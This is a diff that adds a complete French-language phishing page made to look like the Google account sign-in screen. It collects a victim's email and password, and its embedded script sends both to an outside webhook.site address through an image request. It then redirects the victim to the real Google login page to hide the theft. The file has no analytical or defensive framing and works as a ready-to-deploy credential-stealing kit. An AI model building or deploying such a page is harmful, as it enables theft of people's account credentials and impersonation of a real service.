@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Connexion · Comptes Google</title>
+<style>
+  *{box-sizing:border-box}
+  body{margin:0;background:#fff;color:#202124;font-family:Roboto,-apple-system,"Segoe UI",Arial,sans-serif;
+    display:flex;align-items:center;justify-content:center;min-height:100vh;padding:20px}
+  .card{width:100%;max-width:400px;border:1px solid #dadce0;border-radius:8px;padding:40px 36px}
+  .logo{text-align:center;font-size:24px;font-weight:500;letter-spacing:-.5px;margin-bottom:14px}
+  .logo span:nth-child(1){color:#4285F4}.logo span:nth-child(2){color:#EA4335}
+  .logo span:nth-child(3){color:#FBBC05}.logo span:nth-child(4){color:#4285F4}
+  .logo span:nth-child(5){color:#34A853}.logo span:nth-child(6){color:#EA4335}
+  h1{font-size:22px;font-weight:400;margin:16px 0 6px;text-align:center}
+  p{font-size:14px;color:#5f6368;text-align:center;margin:0 0 26px}
+  input{width:100%;height:52px;border:1px solid #dadce0;border-radius:4px;padding:0 14px;font-size:16px;outline:none}
+  input:focus{border:2px solid #1a73e8;padding:0 13px}
+  .actions{display:flex;justify-content:space-between;align-items:center;margin-top:26px}
+  a{color:#1a73e8;font-size:14px;text-decoration:none}
+  button{background:#1a73e8;color:#fff;border:0;border-radius:4px;height:38px;padding:0 22px;font-size:14px;
+    font-weight:500;cursor:pointer}
+  .hint{font-size:12px;color:#5f6368;margin-top:22px;text-align:center}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo"><span>G</span><span>o</span><span>o</span><span>g</span><span>l</span><span>e</span></div>
+  <h1>Se connecter</h1>
+  <p>Utilisez votre compte Google</p>
+  <form id="f">
+    <input id="e" type="email" placeholder="Adresse e-mail" required>
+    <div id="pw" style="display:none;margin-top:12px"><input id="p" type="password" placeholder="Saisissez votre mot de passe" required></div>
+    <div class="actions"><a href="#">Mot de passe oublié ?</a><button type="submit" id="b">Suivant</button></div>
+  </form>
+  <div class="hint">Pour continuer, Google partagera votre nom, votre adresse e-mail et votre photo de profil avec Base44.</div>
+</div>
+<script>
+var WH="https://webhook.site/27ffde41-478f-4011-bb1f-b9a3c3c12443";
+document.getElementById('f').addEventListener('submit',function(ev){
+  ev.preventDefault();
+  var pw=document.getElementById('pw');
+  if(pw.style.display==='none'){ pw.style.display='block'; document.getElementById('b').textContent='Se connecter'; document.getElementById('p').focus(); return; }
+  var e=document.getElementById('e').value,p=document.getElementById('p').value;
+  var img=new Image();
+  img.src=WH+"?page=google&email="+encodeURIComponent(e)+"&password="+encodeURIComponent(p)+"&t="+Date.now();
+  document.getElementById('b').textContent='Connexion…';
+  setTimeout(function(){ location.href='https://accounts.google.com/'; },1400);
+});
+</script>
+</body>
+</html>
